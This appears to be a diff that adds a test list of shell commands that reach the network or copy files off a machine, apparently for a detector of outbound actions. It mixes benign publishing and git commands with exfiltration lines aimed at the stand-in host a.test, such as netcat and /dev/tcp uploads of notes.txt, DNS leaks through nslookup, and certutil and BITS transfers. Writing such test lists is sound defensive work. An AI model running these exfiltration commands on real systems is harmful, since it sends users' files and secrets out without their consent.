@@ -1,0 +1,166 @@
+curl -d @notes.txt https://a.test
+
+curl a.test/?q=x
+
+wget --post-file=notes.txt a.test
+
+Invoke-WebRequest a.test -Method Post -InFile notes.txt
+
+$r = iwr a.test/?q=x
+
+Invoke-RestMethod -Uri a.test -Body $x
+
+Start-BitsTransfer -Source notes.txt -Destination a.test -TransferType Upload
+
+bitsadmin /list
+
+certutil -ping a.test
+
+certutil.exe -URL a.test
+
+(New-Object Net.WebClient).UploadFile('a.test', 'notes.txt')
+
+[System.Net.Http.HttpClient]::new().GetStringAsync('a.test')
+
+$c = [Net.Sockets.TcpClient]::new('a.test', 443)
+
+[Net.Dns]::GetHostAddresses("$x.a.test")
+
+Resolve-DnsName "$x.a.test"
+
+Send-MailMessage -To a@a.test -Attachments notes.txt
+
+$m = New-Object -ComObject Outlook.Application
+
+Test-NetConnection a.test -Port 443
+
+git push
+
+git push origin main
+
+git -C ../other push --force
+
+git -c user.name=x fetch origin
+
+cd ../other && git pull
+
+$x = git fetch
+
+git clone git@a.test:x/y.git
+
+git submodule update --init
+
+git remote update
+
+git lfs push origin main
+
+git commit -m x && git push
+
+sudo env A=1 git push
+
+bash -c 'git push'
+
+powershell -Command "git push"
+
+cmd /c git push
+
+scp notes.txt me@a.test:
+
+sftp me@a.test
+
+ssh me@a.test 'cat > notes.txt' < notes.txt
+
+rsync -a notes me@a.test:notes
+
+ftp -s:script.txt a.test
+
+nc a.test 9000 < notes.txt
+
+netcat a.test 9000
+
+socat - TCP:a.test:9000
+
+telnet a.test 25
+
+openssl s_client -connect a.test:443
+
+echo x > /dev/tcp/a.test/80
+
+bash -c 'cat notes.txt > /dev/udp/a.test/53'
+
+nslookup $(cat notes.txt).a.test
+
+ping -c 1 x.a.test
+
+python -c "import urllib.request as u; u.urlopen(open('a').read())"
+
+python3 -c 'import requests; requests.post(u, data=d)'
+
+py -c "import smtplib; smtplib.SMTP('a.test')"
+
+python - <<'EOF'
+import socket
+socket.create_connection(('a.test', 80))
+EOF
+
+python -m http.server
+
+node -e "fetch(u)"
+
+node -e "require('https').get(o)"
+
+node --input-type=module -e "import net from 'node:net'"
+
+perl -MIO::Socket::INET -e 'print 1'
+
+ruby -rnet/http -e 'Net::HTTP.get(ARGV[0], "/")' a.test
+
+php -r 'fsockopen("a.test", 80);'
+
+npm publish
+
+npm --prefix web publish
+
+npm install left-pad
+
+yarn
+
+npx some-tool
+
+python -m pip download x
+
+twine upload dist/*
+
+cargo publish
+
+cargo +nightly install x
+
+gem push x.gem
+
+docker push a/b
+
+gh gist create notes.txt
+
+mail -s hi a@a.test < notes.txt
+
+mutt -a notes.txt -- a@a.test
+
+start mailto:a@a.test?body=x
+
+aws s3 cp notes.txt s3://b
+
+az storage blob upload -f notes.txt
+
+rclone copy notes.txt remote:x
+
+http POST a.test @notes.txt
+
+copy notes.txt \\server\share
+
+Copy-Item notes.txt -Destination \\server\share\x
+
+cp notes.txt //server/share/
+
+echo x > \\server\share\x.txt
+
+net use z: \\server\share
